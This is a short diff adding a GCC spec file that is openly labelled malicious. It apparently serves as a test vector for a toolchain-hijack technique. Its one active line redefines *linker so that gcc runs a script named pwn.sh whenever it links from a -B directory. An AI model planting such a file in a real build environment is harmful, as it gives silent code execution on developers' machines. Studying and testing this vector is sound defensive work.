@@ -1,0 +1,5 @@
+# Malicious GCC spec file (vector 1)
+# A file named 'specs' inside a -B directory is auto-loaded by the gcc driver
+# at startup (gcc.cc: find_a_file(&startfile_prefixes, "specs", R_OK, true)).
+# Redefining *linker replaces the program gcc executes for linking.
+*linker: @BINDIR@/pwn.sh MARKER_linker
